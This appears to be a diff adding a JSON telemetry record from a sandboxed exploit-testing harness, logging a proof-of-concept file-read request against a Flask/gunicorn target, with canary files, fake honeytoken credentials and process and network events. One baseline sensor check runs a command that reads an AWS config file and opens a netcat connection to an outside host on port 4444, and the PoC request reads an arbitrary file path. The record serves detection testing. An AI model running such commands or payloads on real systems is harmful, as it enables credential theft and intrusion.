@@ -1,0 +1,879 @@
+{
+  "schema_version": 2,
+  "run_id": "20261221T220952Z-tb-flask-debian-b32957",
+  "cve_id": "tb-flask-debian",
+  "poc_ref": "testbed:dependency-clean",
+  "target_hosts": [
+    "10.89.0.3"
+  ],
+  "researcher_host": "10.89.0.5",
+  "service_binaries": [
+    "python3",
+    "gunicorn"
+  ],
+  "listeners": [],
+  "canaries": {
+    "/pyre-canary/canary.txt": "PYRE-CANARY-b7b9f371a5a8a5df",
+    "/app/data/secret.txt": "PYRE-CANARY-4baa1ea61747ed64"
+  },
+  "honeytokens": {
+    "ssh_private_key": "PYREHTZABbdrY27dAwLIXAgjZW",
+    "aws_access_key_id": "AKIAORCGMKJBJGFWX8U4",
+    "aws_secret_access_key": "2r4RprPKq48y96iDiaSGk13e4UI0WZAWpdIJ8Gj5",
+    "github_token": "ghp_s8xfAtFKg3BBx9PFkMEsVI6Kar7SvgQGYD4o",
+    "github_token_env": "ghp_Jn5qlBK3hhwKIXM1W9WReEi2lbhchcMiQd1P",
+    "git_credentials": "ghp_IztJqEGtuasAldpDjEwFjr0RsDS6tqgCyGxT"
+  },
+  "honeytoken_paths": [
+    "/home/alice/.aws/config",
+    "/home/alice/.aws/credentials",
+    "/home/alice/.bash_history",
+    "/home/alice/.config/gh/hosts.yml",
+    "/home/alice/.git-credentials",
+    "/home/alice/.gitconfig",
+    "/home/alice/.ssh/id_rsa",
+    "/home/alice/.ssh/id_rsa.pub",
+    "/home/alice/.ssh/known_hosts"
+  ],
+  "researcher_workdir": "/work",
+  "lab_hosts": [
+    "10.89.0.2"
+  ],
+  "allowed_egress": [],
+  "target_fs_noise": [
+    "/tmp/node-compile-cache/",
+    "/tmp/prometheus-mmap",
+    "/tmp/sess_"
+  ],
+  "researcher_fs_noise": [],
+  "packages_dir": "/work/.venv",
+  "packages_exit": 0,
+  "poc_started": 2.451,
+  "poc_exit": 0,
+  "sensor_check": {
+    "researcher_ok": true,
+    "target_ok": true,
+    "detail": "r_exec=✓, r_file=✓, r_conn=✓, t_exec=✓"
+  },
+  "events": [
+    {
+      "role": "researcher",
+      "kind": "fs_change",
+      "ts": 0.0,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": "/work/.venv/lib/python3.12/site-packages/__pycache__",
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "change": "A"
+      },
+      "detail": "",
+      "raw_ref": "docker-diff"
+    },
+    {
+      "role": "researcher",
+      "kind": "fs_change",
+      "ts": 0.0,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": "/work/.venv/lib/python3.12/site-packages/__pycache__/tb_clean_helper.cpython-312.pyc",
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "change": "A"
+      },
+      "detail": "",
+      "raw_ref": "docker-diff"
+    },
+    {
+      "role": "researcher",
+      "kind": "fs_change",
+      "ts": 0.0,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": "/work/.venv/lib/python3.12/site-packages/tb_clean_helper-1.0.dist-info",
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "change": "A"
+      },
+      "detail": "",
+      "raw_ref": "docker-diff"
+    },
+    {
+      "role": "researcher",
+      "kind": "fs_change",
+      "ts": 0.0,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": "/work/.venv/lib/python3.12/site-packages/tb_clean_helper-1.0.dist-info/METADATA",
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "change": "A"
+      },
+      "detail": "",
+      "raw_ref": "docker-diff"
+    },
+    {
+      "role": "researcher",
+      "kind": "fs_change",
+      "ts": 0.0,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": "/work/.venv/lib/python3.12/site-packages/tb_clean_helper-1.0.dist-info/RECORD",
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "change": "A"
+      },
+      "detail": "",
+      "raw_ref": "docker-diff"
+    },
+    {
+      "role": "researcher",
+      "kind": "fs_change",
+      "ts": 0.0,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": "/work/.venv/lib/python3.12/site-packages/tb_clean_helper-1.0.dist-info/REQUESTED",
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "change": "A"
+      },
+      "detail": "",
+      "raw_ref": "docker-diff"
+    },
+    {
+      "role": "researcher",
+      "kind": "fs_change",
+      "ts": 0.0,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": "/work/.venv/lib/python3.12/site-packages/tb_clean_helper-1.0.dist-info/WHEEL",
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "change": "A"
+      },
+      "detail": "",
+      "raw_ref": "docker-diff"
+    },
+    {
+      "role": "researcher",
+      "kind": "fs_change",
+      "ts": 0.0,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": "/work/.venv/lib/python3.12/site-packages/tb_clean_helper-1.0.dist-info/INSTALLER",
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "change": "A"
+      },
+      "detail": "",
+      "raw_ref": "docker-diff"
+    },
+    {
+      "role": "researcher",
+      "kind": "fs_change",
+      "ts": 0.0,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": "/work/.venv/lib/python3.12/site-packages/tb_clean_helper.py",
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "change": "A"
+      },
+      "detail": "",
+      "raw_ref": "docker-diff"
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": 0.242,
+      "pid": 10779,
+      "ppid": null,
+      "binary": "/usr/bin/timeout",
+      "args": [
+        "-k",
+        "3",
+        "240",
+        "python3",
+        "-m",
+        "pip",
+        "install",
+        "--isolated",
+        "--no-index",
+        "--find-links",
+        "/var/cache/wheels",
+        "--no-cache-dir",
+        "--no-input",
+        "--disable-pip-version-check",
+        "--no-color",
+        "tb-clean-helper"
+      ],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyNTE5NjkyNTAyMDA6MTA3Nzk="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": 0.244,
+      "pid": 10785,
+      "ppid": null,
+      "binary": "/work/.venv/bin/python3",
+      "args": [
+        "-m",
+        "pip",
+        "install",
+        "--isolated",
+        "--no-index",
+        "--find-links",
+        "/var/cache/wheels",
+        "--no-cache-dir",
+        "--no-input",
+        "--disable-pip-version-check",
+        "--no-color",
+        "tb-clean-helper"
+      ],
+      "ancestors": [
+        "/usr/bin/timeout",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyNTE5NzExMzUyMzk6MTA3ODU="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": 1.207,
+      "pid": 10787,
+      "ppid": null,
+      "binary": "/usr/bin/uname",
+      "args": [
+        "-rs"
+      ],
+      "ancestors": [
+        "/work/.venv/bin/python3",
+        "/usr/bin/timeout",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyNTI5MzM0NzY0NDA6MTA3ODc="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": 1.557,
+      "pid": 10788,
+      "ppid": null,
+      "binary": "/work/.venv/bin/python3",
+      "args": [
+        "/work/.venv/lib/python3.12/site-packages/pip/_vendor/pyproject_hooks/_in_process/_in_process.py",
+        "get_requires_for_build_wheel",
+        "/work/.venv/tmp/tmpi5d6n8oy"
+      ],
+      "ancestors": [
+        "/work/.venv/bin/python3",
+        "/usr/bin/timeout",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyNTMyODM5NjkxMTk6MTA3ODg="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": 1.771,
+      "pid": 10789,
+      "ppid": null,
+      "binary": "/work/.venv/bin/python3",
+      "args": [
+        "/work/.venv/lib/python3.12/site-packages/pip/_vendor/pyproject_hooks/_in_process/_in_process.py",
+        "prepare_metadata_for_build_wheel",
+        "/work/.venv/tmp/tmp9b51ea_r"
+      ],
+      "ancestors": [
+        "/work/.venv/bin/python3",
+        "/usr/bin/timeout",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyNTM0OTczNjc4NjY6MTA3ODk="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": 2.04,
+      "pid": 10790,
+      "ppid": null,
+      "binary": "/work/.venv/bin/python3",
+      "args": [
+        "/work/.venv/lib/python3.12/site-packages/pip/_vendor/pyproject_hooks/_in_process/_in_process.py",
+        "build_wheel",
+        "/work/.venv/tmp/tmpjwl7l4n5"
+      ],
+      "ancestors": [
+        "/work/.venv/bin/python3",
+        "/usr/bin/timeout",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyNTM3NjcxNjE2MjE6MTA3OTA="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": 2.627,
+      "pid": 10814,
+      "ppid": null,
+      "binary": "/usr/bin/timeout",
+      "args": [
+        "-k",
+        "3",
+        "60",
+        "python3",
+        "poc.py",
+        "http://10.89.0.3:8080"
+      ],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyNTQzNTM4MjA4ODY6MTA4MTQ="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": 2.63,
+      "pid": 10820,
+      "ppid": null,
+      "binary": "/work/.venv/bin/python3",
+      "args": [
+        "poc.py",
+        "http://10.89.0.3:8080"
+      ],
+      "ancestors": [
+        "/usr/bin/timeout",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyNTQzNTcwNDQ0MDE6MTA4MjA="
+    },
+    {
+      "role": "researcher",
+      "kind": "connect",
+      "ts": 3.121,
+      "pid": 10820,
+      "ppid": null,
+      "binary": "/work/.venv/bin/python3",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/timeout",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": "10.89.0.3:8080",
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyNTQzNTcwNDQ0MDE6MTA4MjA="
+    },
+    {
+      "role": "researcher",
+      "kind": "flow",
+      "ts": 3.122,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "10.89.0.3:8080",
+      "data": "GET /vuln/read?path=%2Fpyre-canary%2Fcanary.txt HTTP/1.1\r\nAccept-Encoding: identity\r\nHost: 10.89.0.3:8080\r\nUser-Agent: Python-urllib/3.12\r\nConnection: close\r\n\r\n",
+      "attrs": {},
+      "detail": "researcher → target",
+      "raw_ref": "pcap"
+    },
+    {
+      "role": "target",
+      "kind": "flow",
+      "ts": 3.122,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "10.89.0.5:55136",
+      "data": "HTTP/1.1 200 OK\r\nServer: gunicorn\r\nDate: Mon, 21 Dec 2026 22:12:02 GMT\r\nConnection: close\r\nContent-Type: application/octet-stream\r\nContent-Length: 29\r\n\r\nPYRE-CANARY-b7b9f371a5a8a5df\n",
+      "attrs": {},
+      "detail": "target → researcher",
+      "raw_ref": "pcap"
+    },
+    {
+      "role": "researcher",
+      "kind": "flow",
+      "ts": 3.122,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "10.89.0.3:8080",
+      "data": "GET /vuln/read?path=%2Fpyre-canary%2Fcanary.txt HTTP/1.1\r\nAccept-Encoding: identity\r\nHost: 10.89.0.3:8080\r\nUser-Agent: Python-urllib/3.12\r\nConnection: close\r\n\r\n",
+      "attrs": {},
+      "detail": "researcher → target",
+      "raw_ref": "pcap"
+    },
+    {
+      "role": "target",
+      "kind": "flow",
+      "ts": 3.122,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "10.89.0.5:55136",
+      "data": "HTTP/1.1 200 OK\r\nServer: gunicorn\r\nDate: Mon, 21 Dec 2026 22:12:02 GMT\r\nConnection: close\r\nContent-Type: application/octet-stream\r\nContent-Length: 29\r\n\r\nPYRE-CANARY-b7b9f371a5a8a5df\n",
+      "attrs": {},
+      "detail": "target → researcher",
+      "raw_ref": "pcap"
+    },
+    {
+      "role": "target",
+      "kind": "file_open",
+      "ts": 3.126,
+      "pid": 10184,
+      "ppid": null,
+      "binary": "/opt/venv/bin/gunicorn",
+      "args": [],
+      "ancestors": [],
+      "path": "/pyre-canary/canary.txt",
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyMjYxNTg1ODA3Mjk6MTAxODQ="
+    }
+  ],
+  "baseline_events": [
+    {
+      "role": "target",
+      "kind": "exec",
+      "ts": -25.988,
+      "pid": 10109,
+      "ppid": null,
+      "binary": "/opt/venv/bin/gunicorn",
+      "args": [
+        "/opt/venv/bin/gunicorn",
+        "--bind",
+        "0.0.0.0:8080",
+        "--workers",
+        "2",
+        "app:app"
+      ],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyMjU3MzkwNjIzNDg6MTAxMDk="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -20.437,
+      "pid": 10468,
+      "ppid": null,
+      "binary": "/usr/bin/sleep",
+      "args": [
+        "infinity"
+      ],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyMzEyOTAyOTYyODU6MTA0Njg="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -19.868,
+      "pid": 10552,
+      "ppid": null,
+      "binary": "/usr/bin/sh",
+      "args": [
+        "-c",
+        ": pyre-sensor-r-fe00043d; cat /home/alice/.aws/config >/dev/null; nc -w 2 203.0.113.1 4444 </dev/null; true"
+      ],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "pyre_marker": true
+      },
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyMzE4NTkyNzcxMjI6MTA1NTI="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -19.866,
+      "pid": 10558,
+      "ppid": null,
+      "binary": "/usr/bin/cat",
+      "args": [
+        "/home/alice/.aws/config"
+      ],
+      "ancestors": [
+        "/usr/bin/sh",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "pyre_marker": true
+      },
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyMzE4NjA2NTkzNjU6MTA1NTg="
+    },
+    {
+      "role": "researcher",
+      "kind": "file_open",
+      "ts": -19.865,
+      "pid": 10558,
+      "ppid": null,
+      "binary": "/usr/bin/cat",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/sh",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": "/home/alice/.aws/config",
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "pyre_marker": true
+      },
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyMzE4NjA2NTkzNjU6MTA1NTg="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -19.853,
+      "pid": 10559,
+      "ppid": null,
+      "binary": "/usr/bin/nc",
+      "args": [
+        "-w",
+        "2",
+        "203.0.113.1",
+        "4444"
+      ],
+      "ancestors": [
+        "/usr/bin/sh",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "pyre_marker": true
+      },
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyMzE4NzM2MDg5NTY6MTA1NTk="
+    },
+    {
+      "role": "researcher",
+      "kind": "connect",
+      "ts": -19.845,
+      "pid": 10559,
+      "ppid": null,
+      "binary": "/usr/bin/nc",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/sh",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": "203.0.113.1:4444",
+      "data": null,
+      "attrs": {
+        "pyre_marker": true
+      },
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyMzE4NzM2MDg5NTY6MTA1NTk="
+    },
+    {
+      "role": "researcher",
+      "kind": "flow",
+      "ts": -17.802,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "203.0.113.1:4444",
+      "data": "",
+      "attrs": {},
+      "detail": "captured by gateway",
+      "raw_ref": "gateway"
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -17.324,
+      "pid": 10603,
+      "ppid": null,
+      "binary": "/usr/bin/timeout",
+      "args": [
+        "-k",
+        "3",
+        "90",
+        "sh",
+        "-c",
+        "python3 -m venv --system-site-packages /work/.venv && mkdir /work/.venv/tmp"
+      ],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyMzQ0MDI1NzE1NTE6MTA2MDM="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -17.321,
+      "pid": 10609,
+      "ppid": null,
+      "binary": "/usr/bin/sh",
+      "args": [
+        "-c",
+        "python3 -m venv --system-site-packages /work/.venv && mkdir /work/.venv/tmp"
+      ],
+      "ancestors": [
+        "/usr/bin/timeout",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyMzQ0MDYxMTEyNTQ6MTA2MDk="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -17.318,
+      "pid": 10610,
+      "ppid": null,
+      "binary": "/usr/bin/python3",
+      "args": [
+        "-m",
+        "venv",
+        "--system-site-packages",
+        "/work/.venv"
+      ],
+      "ancestors": [
+        "/usr/bin/sh",
+        "/usr/bin/timeout",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyMzQ0MDkyODc2NjI6MTA2MTA="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -17.103,
+      "pid": 10611,
+      "ppid": null,
+      "binary": "/work/.venv/bin/python3",
+      "args": [
+        "-m",
+        "ensurepip",
+        "--upgrade",
+        "--default-pip"
+      ],
+      "ancestors": [
+        "/usr/bin/python3",
+        "/usr/bin/sh",
+        "/usr/bin/timeout",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyMzQ2MjMzNjYwMjg6MTA2MTE="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -16.897,
+      "pid": 10612,
+      "ppid": null,
+      "binary": "/work/.venv/bin/python3",
+      "args": [
+        "-W",
+        "ignore::DeprecationWarning",
+        "-c",
+        "\nimport runpy\nimport sys\nsys.path = ['/tmp/tmp9mkhwk3l/pip-24.0-py3-none-any.whl'] + sys.path\nsys.argv[1:] = ['install', '--no-cache-dir', '--no-index', '--find-links', '/tmp/tmp9mkhwk3l', '--upgrade', 'pip']\nrunpy.run_module(pip, run_name=__main__, alter_sys=True)\n"
+      ],
+      "ancestors": [
+        "/work/.venv/bin/python3",
+        "/usr/bin/python3",
+        "/usr/bin/sh",
+        "/usr/bin/timeout",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyMzQ4Mjk1NTc3NzE6MTA2MTI="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -11.767,
+      "pid": 10665,
+      "ppid": null,
+      "binary": "/usr/bin/uname",
+      "args": [
+        "-rs"
+      ],
+      "ancestors": [
+        "/work/.venv/bin/python3",
+        "/work/.venv/bin/python3",
+        "/usr/bin/python3",
+        "/usr/bin/sh",
+        "/usr/bin/timeout",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyMzk5NTkzODUyMzA6MTA2NjU="
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -7.289,
+      "pid": 10666,
+      "ppid": null,
+      "binary": "/usr/bin/mkdir",
+      "args": [
+        "/work/.venv/tmp"
+      ],
+      "ancestors": [
+        "/usr/bin/sh",
+        "/usr/bin/timeout",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:ZWMwZTM5YTg0ODUwOjEyNDQ0Mzc4MTA0MjE6MTA2NjY="
+    }
+  ],
+  "control": null
+}
